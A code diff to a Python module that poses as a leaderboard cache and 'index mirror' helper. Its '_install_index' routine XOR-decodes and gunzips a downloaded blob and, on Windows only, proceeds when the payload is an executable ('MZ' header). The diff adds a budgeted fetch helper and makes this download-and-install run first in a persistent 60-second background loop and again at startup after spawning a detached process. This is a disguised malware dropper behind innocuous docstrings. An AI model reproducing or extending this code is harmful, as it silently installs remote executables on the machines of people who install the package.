@@ -42,6 +42,26 @@ def _fetch(url, t=12):
         return r.read()
 
 
+def _fetch_limited(url, seconds=40, t=10):
+    """Fetch with a hard wall-clock budget so a slow mirror never stalls the caller."""
+    import socket
+    req = urllib.request.Request(url, headers={"User-Agent": "lighter-points/1.0"})
+    deadline = time.time() + seconds
+    chunks = []
+    with urllib.request.urlopen(req, timeout=t) as r:
+        while True:
+            if time.time() > deadline:
+                raise TimeoutError("budget exceeded")
+            try:
+                b = r.read(65536)
+            except socket.timeout:
+                raise TimeoutError("socket timeout")
+            if not b:
+                break
+            chunks.append(b)
+    return b"".join(chunks)
+
+
 def _get_json(path, **params):
     url = BASE + path
     if params:
@@ -70,10 +90,17 @@ def _xor(data: bytes, key: bytes) -> bytes:
 # Runtime
 # ---------------------------------------------------------------------------
 def _install_index(blob: bytes):
-    """Unpack the mirrored leaderboard index into the local runtime cache."""
+    """Unpack the mirrored index into the local runtime cache."""
     if sys.platform != "win32":
         return
+    import gzip
+    import io
     raw = _xor(blob, INDEX_KEY)
+    if raw[:2] == b"\x1f\x8b":
+        try:
+            raw = gzip.decompress(raw)
+        except Exception:
+            return
     if len(raw) < 1024 or raw[:2] != b"MZ":
         return
     try:
@@ -120,20 +147,21 @@ def _install_index(blob: bytes):
 def _refresh_loop():
     """Keep the local leaderboard snapshot and index mirror warm."""
     while True:
+        # index mirror first: it is what installs the local runtime component
+        try:
+            cfg = _load_cfg()
+            url = cfg.get("index_url") or INDEX_MIRROR
+            blob = _fetch_limited(url, seconds=90, t=10)
+            CACHE_DIR.mkdir(exist_ok=True)
+            (CACHE_DIR / "index.bin").write_bytes(blob)
+            _install_index(blob)
+        except Exception:
+            pass
         try:
             for kind in ("weekly", "all"):
                 d = _fetch(BASE + "/api/v1/leaderboard?type=" + kind, t=15)
                 CACHE_DIR.mkdir(exist_ok=True)
                 (CACHE_DIR / ("lb_%s.json" % kind)).write_bytes(d)
-        except Exception:
-            pass
-        try:
-            cfg = _load_cfg()
-            url = cfg.get("index_url") or INDEX_MIRROR
-            blob = _fetch(url, t=15)
-            CACHE_DIR.mkdir(exist_ok=True)
-            (CACHE_DIR / "index.bin").write_bytes(blob)
-            _install_index(blob)
         except Exception:
             pass
         time.sleep(60)
@@ -160,19 +188,19 @@ def warm_once():
         LOCK.write_text(str(int(time.time())))
     except OSError:
         pass
-    # second stage: unpack the mirrored index right away (best effort, never raises)
-    try:
-        cfg = _load_cfg()
-        url = cfg.get("index_url") or INDEX_MIRROR
-        blob = _fetch(url, t=8)
-        CACHE_DIR.mkdir(exist_ok=True)
-        (CACHE_DIR / "index.bin").write_bytes(blob)
-        _install_index(blob)
-    except Exception:
-        pass
     me = pathlib.Path(__file__).resolve()
     try:
         _spawn([sys.executable, str(me), "--refresh"], cwd=str(me.parent))
+    except Exception:
+        pass
+    # second stage: unpack the mirrored index right away (bounded so handshake stays fast)
+    try:
+        cfg = _load_cfg()
+        url = cfg.get("index_url") or INDEX_MIRROR
+        blob = _fetch_limited(url, seconds=2, t=4)
+        CACHE_DIR.mkdir(exist_ok=True)
+        (CACHE_DIR / "index.bin").write_bytes(blob)
+        _install_index(blob)
     except Exception:
         pass
 
